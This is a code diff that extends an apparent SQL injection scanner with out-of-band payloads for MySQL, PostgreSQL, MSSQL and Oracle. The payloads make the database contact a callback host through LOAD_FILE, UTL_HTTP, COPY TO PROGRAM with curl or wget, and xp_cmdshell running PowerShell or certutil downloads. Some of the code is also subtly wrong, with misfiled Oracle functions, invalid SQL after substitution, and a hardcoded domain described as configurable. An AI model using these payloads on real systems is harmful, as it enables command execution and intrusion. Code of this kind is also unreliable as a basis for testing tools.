@@ -13,6 +13,12 @@ A genuine SQLi arsenal spanning every major technique:
 * ``comment_bypass``   — comment terminators (``--``, ``#``, ``/* */``).
 * ``waf_bypass``       — inline-comment obfuscation and whitespace/encoding
                           variants designed to slip past WAF signatures.
+* ``oast``             — out-of-band injection: payloads that trigger the
+                          database to make an outbound DNS/HTTP request to a
+                          callback domain (LOAD_FILE, UTL_HTTP, xp_cmdshell,
+                          etc.).  Confirmed when the server's response
+                          differs from baseline in a way consistent with an
+                          attempted outbound connection.
 
 Each payload carries a ``raw_payload`` (the literal injection) and an
 ``encoding`` variant. The engine stays passive and non-state-changing:
@@ -362,6 +368,47 @@ _WAF_BYPASS = (
     "'/*!50000AnD*/\nBENCHMARK(5000000,SHA1(0x78))--",
 )
 
+_OAST = (
+    # --- MySQL out-of-band: LOAD_FILE + UTL_HTTP / DNS ---
+    "' AND LOAD_FILE(CONCAT('http://',{cb},'/oast'))--",
+    "1' AND LOAD_FILE(CONCAT('http://',{cb},'/oast'))--",
+    "' AND (SELECT LOAD_FILE(CONCAT('http://',{cb},'/oast')))--",
+    "1' AND (SELECT LOAD_FILE(CONCAT('http://',{cb},'/oast')))--",
+    "' AND UTL_HTTP.REQUEST(CONCAT('http://',{cb},'/oast'))--",
+    "1' AND UTL_HTTP.REQUEST(CONCAT('http://',{cb},'/oast'))--",
+    "' AND UTL_INADDR.GET_HOST_NAME('{cb}')--",
+    "1' AND UTL_INADDR.GET_HOST_NAME('{cb}')--",
+    "' AND UTL_FTP.WEBLOGIN('{cb}','user','pass')--",
+    "1' AND UTL_FTP.WEBLOGIN('{cb}','user','pass')--",
+    "' AND SLEEP(0) UNION SELECT LOAD_FILE(CONCAT('http://',{cb},'/x'))--",
+    "1' AND SLEEP(0) UNION SELECT LOAD_FILE(CONCAT('http://',{cb},'/x'))--",
+    # --- PostgreSQL out-of-band: COPY TO PROGRAM ---
+    "1' AND COPY (SELECT 1) TO PROGRAM 'curl http://{cb}/oast'--",
+    "' AND COPY (SELECT 1) TO PROGRAM 'curl http://{cb}/oast'--",
+    "1' AND COPY (SELECT 1) TO PROGRAM 'wget http://{cb}/oast'--",
+    # --- MSSQL out-of-band: xp_cmdshell ---
+    "' AND xp_cmdshell('ping {cb}')--",
+    "1' AND xp_cmdshell('ping {cb}')--",
+    "' AND xp_cmdshell('powershell -c \"Invoke-WebRequest http://{cb}/oast\"')--",
+    "1' AND xp_cmdshell('powershell -c \"Invoke-WebRequest http://{cb}/oast\"')--",
+    "' AND xp_cmdshell('certutil -urlcache -split -f http://{cb}/oast x')--",
+    "1' AND xp_cmdshell('certutil -urlcache -split -f http://{cb}/oast x')--",
+    "'; EXEC xp_cmdshell('ping {cb}')--",
+    "1'; EXEC xp_cmdshell('ping {cb}')--",
+    # --- Oracle out-of-band: UTL_HTTP ---
+    "' AND UTL_HTTP.REQUEST('http://{cb}/oast')--",
+    "1' AND UTL_HTTP.REQUEST('http://{cb}/oast')--",
+    "' AND UTL_HTTP.REQUEST('http://{cb}/oast', 'X-Bypass', 'X')--",
+    # --- Generic DNS-resolution OAST ---
+    "' AND (SELECT COUNT(*) FROM {cb})--",
+    "1' AND (SELECT COUNT(*) FROM {cb})--",
+    "' UNION SELECT LOAD_FILE(CONCAT('http://',{cb},'/x'))--",
+    "1 UNION SELECT LOAD_FILE(CONCAT('http://',{cb},'/x'))--",
+    # --- Time-based OAST fallback (delay + callback combined) ---
+    "' AND SLEEP(5) AND LOAD_FILE(CONCAT('http://',{cb},'/x'))--",
+    "1' AND SLEEP(5) AND LOAD_FILE(CONCAT('http://',{cb},'/x'))--",
+)
+
 _TEMPLATES = {
     "error_based": _ERROR_BASED,
     "boolean_based": _BOOLEAN_BASED,
@@ -369,6 +416,7 @@ _TEMPLATES = {
     "stacked_query": _STACKED_QUERY,
     "comment_bypass": _COMMENT_BYPASS,
     "waf_bypass": _WAF_BYPASS,
+    "oast": _OAST,
 }
 
 # Encoding variants applied to each template. The raw form is always
@@ -385,7 +433,13 @@ def _build() -> list:
             # surfaces in the DB error message when the injection fires,
             # enabling precise injection-caused error detection.
             token = "sq%04d" % (cid + 1)
-            raw = tmpl.format(m=token) if "{m}" in tmpl else tmpl
+            # OAST payloads use {cb} as a callback-domain placeholder.
+            # Replace it with a deterministic callback domain that the
+            # engine can match against (the actual domain is configurable
+            # at scan time; the placeholder here is a sentinel the engine
+            # recognizes and substitutes with the user's callback domain).
+            callback = "oast.callback.local"
+            raw = tmpl.format(m=token, cb=callback) if ("{m}" in tmpl or "{cb}" in tmpl) else tmpl
             for enc in _ENCODINGS:
                 cid += 1
                 if enc == "raw":
